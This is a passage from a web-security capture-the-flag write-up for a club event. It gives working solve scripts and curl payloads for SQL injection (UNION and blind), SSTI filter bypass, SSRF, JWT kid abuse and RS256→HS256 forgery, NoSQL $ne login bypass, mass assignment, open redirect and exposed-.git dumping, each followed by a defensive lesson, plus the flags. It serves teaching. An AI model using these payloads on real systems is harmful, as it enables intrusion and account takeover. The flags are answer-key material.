+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1"># fortaleza_mensajero.py (server side)
+</span><span class="n">OBJETO</span> <span class="o">=</span> <span class="p">{</span><span class="sh">"</span><span class="s">__tipo__</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">guardian</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">config</span><span class="sh">"</span><span class="p">:</span> <span class="p">{</span><span class="sh">"</span><span class="s">FLAG</span><span class="sh">"</span><span class="p">:</span> <span class="n">FLAG</span><span class="p">}}</span>
+<span class="n">FILTRO_PLANTILLA</span> <span class="o">=</span> <span class="n">re</span><span class="p">.</span><span class="nf">compile</span><span class="p">(</span><span class="sa">r</span><span class="sh">"</span><span class="s">config|flag</span><span class="sh">"</span><span class="p">,</span> <span class="n">re</span><span class="p">.</span><span class="n">I</span><span class="p">)</span>   <span class="c1"># looks at the raw TEXT, not the resolved key
+</span>
+<span class="k">def</span> <span class="nf">sello</span><span class="p">(</span><span class="n">nombre</span><span class="p">):</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="p">.</span><span class="nf">fullmatch</span><span class="p">(</span><span class="sa">r</span><span class="sh">"</span><span class="s">\{\{(.*)\}\}</span><span class="sh">"</span><span class="p">,</span> <span class="p">(</span><span class="n">nombre</span> <span class="ow">or</span> <span class="sh">""</span><span class="p">).</span><span class="nf">strip</span><span class="p">())</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+        <span class="k">return</span> <span class="sa">f</span><span class="sh">"</span><span class="s">Sello emitido para: </span><span class="si">{</span><span class="n">nombre</span><span class="si">}</span><span class="sh">"</span> <span class="bp">...</span>
+    <span class="n">expr</span> <span class="o">=</span> <span class="n">m</span><span class="p">.</span><span class="nf">group</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">FILTRO_PLANTILLA</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="n">expr</span><span class="p">):</span>
+        <span class="k">return</span> <span class="sh">"</span><span class="s">Esa consulta queda prohibida para el sello.</span><span class="sh">"</span>
+    <span class="n">resultado</span> <span class="o">=</span> <span class="nf">_evaluar</span><span class="p">(</span><span class="n">expr</span><span class="p">)</span>   <span class="c1"># supports self, indexes [...] and string concatenation with +
+</span>    <span class="bp">...</span>
+</code></pre></div></div>
+
+<p>The flag is in <code>self['config']['FLAG']</code>. But the filter forbids the words <code>config</code> and <code>flag</code> in the <strong>raw text</strong> of the expression. Since the interpreter can <strong>concatenate strings with <code>+</code></strong>, I split the words: <code>'con'+'fig'</code> doesn’t contain the substring <code>config</code>, so the filter doesn’t see it, but the interpreter rebuilds it before indexing:</p>
+
+<pre><code class="language-text">{{self['con'+'fig']['FL'+'AG']}}
+</code></pre>
+
+<p>The last detail, purely about transport: that inner <code>+</code> has to be sent <strong>encoded</strong> (<code>%2B</code>), or it gets lost along the way, turned into a space. And since it travels inside another URL (the SSRF one), it ends up <strong>double-encoded</strong>: one layer is undone by the Messenger when it receives the form, and the other by its own <code>parse_qs</code> when it reads the internal URL.</p>
+
+<h3 id="s-end-to-end-exploit">End-to-end exploit</h3>
+
+<p>Putting the six walls together (readable version of the verified <code>solve.py</code>):</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="sh">"""</span><span class="s">Solves La Fortaleza end to end, wall by wall.</span><span class="sh">"""</span>
+<span class="kn">import</span> <span class="n">base64</span>
+<span class="kn">import</span> <span class="n">hashlib</span>
+<span class="kn">import</span> <span class="n">hmac</span>
+<span class="kn">import</span> <span class="n">json</span>
+<span class="kn">import</span> <span class="n">re</span>
+<span class="kn">import</span> <span class="n">urllib.parse</span>
+
+<span class="kn">import</span> <span class="n">requests</span>
+
+<span class="n">base</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8011/fortaleza/</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span><span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="p">.</span><span class="nc">Session</span><span class="p">()</span>
+
+<span class="k">def</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+    <span class="k">if</span> <span class="nf">isinstance</span><span class="p">(</span><span class="n">d</span><span class="p">,</span> <span class="nb">bytes</span><span class="p">):</span>
+        <span class="n">raw</span> <span class="o">=</span> <span class="n">d</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="n">raw</span> <span class="o">=</span> <span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">(</span><span class="n">d</span><span class="p">,</span> <span class="n">separators</span><span class="o">=</span><span class="p">(</span><span class="sh">"</span><span class="s">,</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">:</span><span class="sh">"</span><span class="p">)).</span><span class="nf">encode</span><span class="p">()</span>
+    <span class="k">return</span> <span class="n">base64</span><span class="p">.</span><span class="nf">urlsafe_b64encode</span><span class="p">(</span><span class="n">raw</span><span class="p">).</span><span class="nf">decode</span><span class="p">().</span><span class="nf">rstrip</span><span class="p">(</span><span class="sh">"</span><span class="s">=</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="c1"># --- Wall 2: UNION SQLi, with /**/ instead of spaces ---
+</span><span class="n">inyeccion</span> <span class="o">=</span> <span class="sh">"</span><span class="s">zz%</span><span class="sh">'</span><span class="s">/**/UNION/**/SELECT/**/usuario,clave_md5/**/FROM/**/miembros--</span><span class="sh">"</span>
+<span class="n">volcado</span> <span class="o">=</span> <span class="n">s</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">tablon</span><span class="sh">"</span><span class="p">,</span> <span class="n">params</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">q</span><span class="sh">"</span><span class="p">:</span> <span class="n">inyeccion</span><span class="p">}).</span><span class="n">text</span>
+<span class="n">md5_centinela</span> <span class="o">=</span> <span class="n">re</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="sa">r</span><span class="sh">"</span><span class="s">centinela&lt;/b&gt;.*?([0-9a-f]{32})</span><span class="sh">"</span><span class="p">,</span> <span class="n">volcado</span><span class="p">).</span><span class="nf">group</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+<span class="c1"># --- Wall 3: crack the MD5 with a short wordlist ---
+</span><span class="n">diccionario</span> <span class="o">=</span> <span class="p">[</span><span class="sh">"</span><span class="s">123456</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">password</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">qwerty123</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">dragon</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">princess</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">trustno1</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">superman1</span><span class="sh">"</span><span class="p">]</span>
+<span class="n">clave</span> <span class="o">=</span> <span class="bp">None</span>
+<span class="k">for</span> <span class="n">candidata</span> <span class="ow">in</span> <span class="n">diccionario</span><span class="p">:</span>
+    <span class="k">if</span> <span class="n">hashlib</span><span class="p">.</span><span class="nf">md5</span><span class="p">(</span><span class="n">candidata</span><span class="p">.</span><span class="nf">encode</span><span class="p">()).</span><span class="nf">hexdigest</span><span class="p">()</span> <span class="o">==</span> <span class="n">md5_centinela</span><span class="p">:</span>
+        <span class="n">clave</span> <span class="o">=</span> <span class="n">candidata</span>
+        <span class="k">break</span>
+<span class="n">s</span><span class="p">.</span><span class="nf">post</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">acceso</span><span class="sh">"</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">usuario</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">centinela</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">clave</span><span class="sh">"</span><span class="p">:</span> <span class="n">clave</span><span class="p">})</span>
+
+<span class="c1"># --- Wall 4: JWT with kid → public file → we sign a captain's pass ---
+</span><span class="n">estandarte</span> <span class="o">=</span> <span class="n">s</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">publico/estandarte.txt</span><span class="sh">"</span><span class="p">).</span><span class="n">content</span>
+<span class="n">cabecera</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">({</span><span class="sh">"</span><span class="s">alg</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">HS256</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">kid</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">../publico/estandarte.txt</span><span class="sh">"</span><span class="p">})</span>
+<span class="n">cuerpo</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">({</span><span class="sh">"</span><span class="s">usuario</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">yo</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">rango</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">capitan</span><span class="sh">"</span><span class="p">})</span>
+<span class="n">firma</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">hmac</span><span class="p">.</span><span class="nf">new</span><span class="p">(</span><span class="n">estandarte</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">cabecera</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">cuerpo</span><span class="si">}</span><span class="sh">"</span><span class="p">.</span><span class="nf">encode</span><span class="p">(),</span> <span class="n">hashlib</span><span class="p">.</span><span class="n">sha256</span><span class="p">).</span><span class="nf">digest</span><span class="p">())</span>
+<span class="n">s</span><span class="p">.</span><span class="n">cookies</span><span class="p">.</span><span class="nf">clear</span><span class="p">()</span>   <span class="c1"># drop the login cookie: otherwise the server would read that one and not ours
+</span><span class="n">s</span><span class="p">.</span><span class="n">cookies</span><span class="p">.</span><span class="nf">set</span><span class="p">(</span><span class="sh">"</span><span class="s">fortaleza</span><span class="sh">"</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">cabecera</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">cuerpo</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">firma</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="c1"># --- Walls 5 and 6: SSRF (127.1 bypasses the filter) + SSTI (split words) ---
+# The expression is encoded once (quote); the inner '+' becomes %2B. The POST
+# layer adds the second encoding, which the Messenger's internal parse_qs will undo.
+</span><span class="n">expresion</span> <span class="o">=</span> <span class="n">urllib</span><span class="p">.</span><span class="n">parse</span><span class="p">.</span><span class="nf">quote</span><span class="p">(</span><span class="sh">"</span><span class="s">{{self[</span><span class="sh">'</span><span class="s">con</span><span class="sh">'</span><span class="s">+</span><span class="sh">'</span><span class="s">fig</span><span class="sh">'</span><span class="s">][</span><span class="sh">'</span><span class="s">FL</span><span class="sh">'</span><span class="s">+</span><span class="sh">'</span><span class="s">AG</span><span class="sh">'</span><span class="s">]}}</span><span class="sh">"</span><span class="p">,</span> <span class="n">safe</span><span class="o">=</span><span class="sh">""</span><span class="p">)</span>
+<span class="n">url_interna</span> <span class="o">=</span> <span class="sa">f</span><span class="sh">"</span><span class="s">http://127.1:9000/sello?nombre=</span><span class="si">{</span><span class="n">expresion</span><span class="si">}</span><span class="sh">"</span>
+<span class="n">respuesta</span> <span class="o">=</span> <span class="n">s</span><span class="p">.</span><span class="nf">post</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">mensajero</span><span class="sh">"</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">url</span><span class="sh">"</span><span class="p">:</span> <span class="n">url_interna</span><span class="p">}).</span><span class="n">text</span>
+
+<span class="nf">print</span><span class="p">(</span><span class="n">re</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="sa">r</span><span class="sh">"</span><span class="s">BitBastion\{[^}]+\}</span><span class="sh">"</span><span class="p">,</span> <span class="n">respuesta</span><span class="p">).</span><span class="nf">group</span><span class="p">(</span><span class="mi">0</span><span class="p">))</span>
+</code></pre></div></div>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>python solve_fortaleza.py
+<span class="c"># BitBastion{un1on_md5_kid_ssrf_ssti_t0d0_junt0}</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-10">Flag</h3>
+
+<pre><code class="language-text">BitBastion{un1on_md5_kid_ssrf_ssti_t0d0_junt0}
+</code></pre>
+
+<blockquote class="prompt-tip">
+  <p><strong>Design note:</strong> the “seal” is a deliberately <strong>closed</strong> template interpreter (no real <code>eval</code>/<code>exec</code>): you can read the flag from the <code>self</code> object, but there is no way to touch the real operating system. In an SSTI against actual Jinja2, the same kind of expression (<code>{{ ''.__class__.__mro__[1].__subclasses__() ... }}</code>) does lead to command execution; that is why SSTI is so dangerous and why the sandbox here is simulated.</p>
+</blockquote>
+
+<hr />
+
+<blockquote class="prompt-tip">
+  <p>Each challenge has its own address on the platform: in the commands it is always <code>$URL</code>.</p>
+</blockquote>
+
+<h2 id="s-12--salida-segura-safe-exit-50-pts">12 — Salida segura (Safe Exit) (50 pts)</h2>
+
+<blockquote>
+  <p><em>The club’s portal sends you back home “safely”: it only allows redirects to bitbastion.club. If you manage to send a visitor OUTSIDE the club, the door opens.</em></p>
+</blockquote>
+
+<p><strong>Open redirect.</strong> The “security filter” doesn’t check the destination <em>domain</em>, only that the text <code>bitbastion.club</code> <strong>appears somewhere</strong> in the URL. It is enough to slip it into the <code>?query</code> (or the path) of a domain we control: the filter sees it and gives its approval, but the browser redirects to the real domain.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># bitbastion.club goes in the query -&gt; passes the filter, but the real host is visitante.example</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/ir?a=https%3A%2F%2Fvisitante.example%2F%3Fvuelve%3Dbitbastion.club"</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-11">Flag</h3>
+
+<pre><code class="language-text">BitBastion{r3d1r3cc10n_4b13rt4_p0r_subc4d3n4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lesson: validating URLs by “does it contain this string?” lets everything through. You have to parse the URL and check the <strong>host</strong> against an exact allowlist (<code>urlparse(u).hostname == "bitbastion.club"</code>), or simply not accept external destinations.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-13--tu-perfil-your-profile-100-pts">13 — Tu perfil (Your Profile) (100 pts)</h2>
+
+<blockquote>
+  <p><em>Create your member record with your name, motto and color. The board’s panel is only visible to those with the “directiva” role… and the system only lets you be a “socio”.</em></p>
+</blockquote>
+
+<p><strong>Mass assignment.</strong> The form only shows <code>nombre</code>, <code>lema</code> and <code>color</code>, but the server dumps <strong>all</strong> the received fields onto the user object without an allowlist. We add a <code>rol=directiva</code> that the form never showed:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="nt">-c</span> galletas.txt <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/guardar"</span> <span class="nt">--data</span> <span class="s2">"nombre=intruso&amp;rol=directiva"</span>
+curl <span class="nt">-s</span> <span class="nt">-b</span> galletas.txt <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span>       <span class="c"># now the board's panel is visible</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-12">Flag</h3>
+
+<pre><code class="language-text">BitBastion{m4ss_4ss1gnm3nt_c0l4_3l_r0l}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lesson: never dump the whole request body onto the model. Use an allowlist of user-editable fields; <code>rol</code>, <code>is_admin</code>, <code>saldo</code>… are set on the server.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-14--acceso-del-club-club-access-100-pts">14 — Acceso del club (Club Access) (100 pts)</h2>
+
+<blockquote>
+  <p><em>The access portal stores the members in a document database, and its API accepts JSON. Only the “admin” account sees the flag, and its password is random. What if you didn’t need to know the password?</em></p>
+</blockquote>
+
+<p><strong>NoSQL injection.</strong> The API accepts <code>application/json</code> and uses the value of <code>clave</code> as is in the query. If instead of a string we send a Mongo-style <strong>operator</strong>, <code>{"$ne": "x"}</code> (“not equal to x”), the condition is always true and the login doesn’t need the password:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/login"</span> <span class="nt">-H</span> <span class="s2">"Content-Type: application/json"</span> <span class="se">\</span>
+     <span class="nt">--data</span> <span class="s1">'{"usuario":"admin","clave":{"$ne":"x"}}'</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-13">Flag</h3>
+
+<pre><code class="language-text">BitBastion{n0sql_1ny3ct10n_c0n_oper4d0r_ne}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lesson: treat input JSON as data, not as query structure. Force the fields to <code>str</code>, reject objects where you expect text and use parameterized queries in NoSQL too.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-15--eres-socio-are-you-a-member-150-pts">15 — ¿Eres socio? (Are You a Member?) (150 pts)</h2>
+
+<blockquote>
+  <p><em>A search box checks whether a name belongs to a club member and only answers yes or no. It never shows data… but that YES/NO answer is already enough.</em></p>
+</blockquote>
+
+<p><strong>Blind SQL injection (boolean).</strong> The <code>?u</code> parameter is injectable but returns no rows: only “Afirmativo” or “Negativo”. That single answer is a <strong>boolean oracle</strong>. With <code>zzz' OR (condition) -- </code> we ask things that are true or false, and we extract the flag from <code>secretos.valor</code> character by character with <code>substr()</code> + <code>unicode()</code>, narrowing down each byte by binary search (7 questions per character):</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">urllib.parse</span><span class="p">,</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span>
+
+<span class="n">base</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8015/ciega/</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span>
+<span class="k">def</span> <span class="nf">oraculo</span><span class="p">(</span><span class="n">cond</span><span class="p">):</span>
+    <span class="n">u</span> <span class="o">=</span> <span class="sa">f</span><span class="sh">"</span><span class="s">zzz</span><span class="sh">'</span><span class="s"> OR (</span><span class="si">{</span><span class="n">cond</span><span class="si">}</span><span class="s">) -- </span><span class="sh">"</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nf">urlopen</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">?u=</span><span class="sh">"</span> <span class="o">+</span> <span class="n">urllib</span><span class="p">.</span><span class="n">parse</span><span class="p">.</span><span class="nf">quote</span><span class="p">(</span><span class="n">u</span><span class="p">)).</span><span class="nf">read</span><span class="p">().</span><span class="nf">decode</span><span class="p">()</span>
+    <span class="k">return</span> <span class="sh">"</span><span class="s">Afirmativo</span><span class="sh">"</span> <span class="ow">in</span> <span class="n">r</span>
+
+<span class="n">n</span> <span class="o">=</span> <span class="bp">None</span>
+<span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nf">range</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="mi">80</span><span class="p">):</span>
+    <span class="k">if</span> <span class="nf">oraculo</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">(SELECT length(valor) FROM secretos)=</span><span class="si">{</span><span class="n">i</span><span class="si">}</span><span class="sh">"</span><span class="p">):</span>
+        <span class="n">n</span> <span class="o">=</span> <span class="n">i</span>
+        <span class="k">break</span>
+<span class="n">flag</span> <span class="o">=</span> <span class="sh">""</span>
+<span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nf">range</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="n">n</span> <span class="o">+</span> <span class="mi">1</span><span class="p">):</span>
+    <span class="n">lo</span><span class="p">,</span> <span class="n">hi</span> <span class="o">=</span> <span class="mi">32</span><span class="p">,</span> <span class="mi">126</span>
+    <span class="k">while</span> <span class="n">lo</span> <span class="o">&lt;</span> <span class="n">hi</span><span class="p">:</span>                       <span class="c1"># binary search for the character code
+</span>        <span class="n">mid</span> <span class="o">=</span> <span class="p">(</span><span class="n">lo</span> <span class="o">+</span> <span class="n">hi</span><span class="p">)</span> <span class="o">//</span> <span class="mi">2</span>
+        <span class="k">if</span> <span class="nf">oraculo</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">(SELECT unicode(substr(valor,</span><span class="si">{</span><span class="n">i</span><span class="si">}</span><span class="s">,1)) FROM secretos)&gt;</span><span class="si">{</span><span class="n">mid</span><span class="si">}</span><span class="sh">"</span><span class="p">):</span>
+            <span class="n">lo</span> <span class="o">=</span> <span class="n">mid</span> <span class="o">+</span> <span class="mi">1</span>
+        <span class="k">else</span><span class="p">:</span>
+            <span class="n">hi</span> <span class="o">=</span> <span class="n">mid</span>
+    <span class="n">flag</span> <span class="o">+=</span> <span class="nf">chr</span><span class="p">(</span><span class="n">lo</span><span class="p">)</span>
+<span class="nf">print</span><span class="p">(</span><span class="n">flag</span><span class="p">)</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-14">Flag</h3>
+
+<pre><code class="language-text">BitBastion{bl1nd_sql1_un_b1t_p0r_pr3gunt4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lesson: a query isn’t safe just because it shows no data. As long as the observable behavior (text, status code, response time) depends on the injection, it is exploitable. The defense is still parameterized queries.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-16--el-pase-vip-the-vip-pass-150-pts">16 — El pase VIP (The VIP Pass) (150 pts)</h2>
+
+<blockquote>
+  <p><em>The club issues signed access passes (JWT) and publishes its public key so that anyone can verify them. The admin panel only accepts passes with the “admin” role… and the system only gives you a “socio” one.</em></p>
+</blockquote>
+
+<p><strong>RS256 → HS256 algorithm confusion.</strong> The issuer signs with RS256 (RSA, private key) and publishes the <strong>public</strong> key at <code>/jwt/clave.pem</code>. The verifier picks the algorithm from the token’s header: if we change it to <code>HS256</code>, it will verify with HMAC using <strong>that same public key as the secret</strong>… and we do have the public key. We forge a pass with <code>rol=admin</code>:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">base64</span><span class="p">,</span> <span class="n">hashlib</span><span class="p">,</span> <span class="n">hmac</span><span class="p">,</span> <span class="n">json</span><span class="p">,</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span>
+
+<span class="n">base</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8016/jwt</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span><span class="k">def</span> <span class="nf">b64u</span><span class="p">(</span><span class="n">datos</span><span class="p">):</span>
+    <span class="k">return</span> <span class="n">base64</span><span class="p">.</span><span class="nf">urlsafe_b64encode</span><span class="p">(</span><span class="n">datos</span><span class="p">).</span><span class="nf">rstrip</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">=</span><span class="sh">"</span><span class="p">).</span><span class="nf">decode</span><span class="p">()</span>
+
+<span class="n">pem</span> <span class="o">=</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nf">urlopen</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">/clave.pem</span><span class="sh">"</span><span class="p">).</span><span class="nf">read</span><span class="p">()</span>           <span class="c1"># the HMAC "secret"
+</span><span class="n">hdr</span> <span class="o">=</span> <span class="nf">b64u</span><span class="p">(</span><span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">({</span><span class="sh">"</span><span class="s">alg</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">HS256</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">typ</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">JWT</span><span class="sh">"</span><span class="p">},</span> <span class="n">separators</span><span class="o">=</span><span class="p">(</span><span class="sh">"</span><span class="s">,</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">:</span><span class="sh">"</span><span class="p">)).</span><span class="nf">encode</span><span class="p">())</span>
+<span class="n">pay</span> <span class="o">=</span> <span class="nf">b64u</span><span class="p">(</span><span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">({</span><span class="sh">"</span><span class="s">usuario</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">atacante</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">rol</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">admin</span><span class="sh">"</span><span class="p">},</span> <span class="n">separators</span><span class="o">=</span><span class="p">(</span><span class="sh">"</span><span class="s">,</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">:</span><span class="sh">"</span><span class="p">)).</span><span class="nf">encode</span><span class="p">())</span>
+<span class="n">sig</span> <span class="o">=</span> <span class="nf">b64u</span><span class="p">(</span><span class="n">hmac</span><span class="p">.</span><span class="nf">new</span><span class="p">(</span><span class="n">pem</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">hdr</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">pay</span><span class="si">}</span><span class="sh">"</span><span class="p">.</span><span class="nf">encode</span><span class="p">(),</span> <span class="n">hashlib</span><span class="p">.</span><span class="n">sha256</span><span class="p">).</span><span class="nf">digest</span><span class="p">())</span>
+<span class="n">token</span> <span class="o">=</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">hdr</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">pay</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">sig</span><span class="si">}</span><span class="sh">"</span>
+
+<span class="n">req</span> <span class="o">=</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nc">Request</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">/panel</span><span class="sh">"</span><span class="p">,</span> <span class="n">headers</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">Authorization</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">Bearer </span><span class="sh">"</span> <span class="o">+</span> <span class="n">token</span><span class="p">})</span>
+<span class="nf">print</span><span class="p">(</span><span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nf">urlopen</span><span class="p">(</span><span class="n">req</span><span class="p">).</span><span class="nf">read</span><span class="p">().</span><span class="nf">decode</span><span class="p">())</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-15">Flag</h3>
+
+<pre><code class="language-text">BitBastion{rs256_a_hs256_c0n_l4_cl4v3_publ1c4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lesson: the server must <strong>fix</strong> the expected algorithm (<code>algorithms=["RS256"]</code>), not let the token choose it. A verifier that accepts both RS256 and HS256 with the same key is the classic vulnerability of misused JWT libraries.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-17--despliegue-descuidado-careless-deployment-100-pts">17 — Despliegue descuidado (Careless Deployment) (100 pts)</h2>
+
+<blockquote>
+  <p><em>The club’s site was uploaded “in a hurry” and something extra was left on the server. The page shows nothing interesting, but the project’s history tells a different story.</em></p>
+</blockquote>
+
+<p><strong>Exposed <code>.git/</code> directory.</strong> Deploying by copying the project folder left <code>/.git/</code> publicly accessible. With that, the whole repository and its history can be rebuilt even if the website doesn’t link to anything. The quick way is <code>git-dumper "$URL/.git/" repo</code>; by hand, you walk the chain of objects <code>HEAD → branch → commit → tree → blobs</code>:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">re</span><span class="p">,</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">,</span> <span class="n">zlib</span>
+
+<span class="n">base</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8017/git/.git/</span><span class="sh">"</span>   <span class="c1"># &lt;-- change this to the URL of your deployment
+</span><span class="k">def</span> <span class="nf">leer</span><span class="p">(</span><span class="n">ruta</span><span class="p">):</span>
+    <span class="k">return</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nf">urlopen</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="n">ruta</span><span class="p">).</span><span class="nf">read</span><span class="p">()</span>
+
+<span class="k">def</span> <span class="nf">objeto</span><span class="p">(</span><span class="n">sha</span><span class="p">):</span>
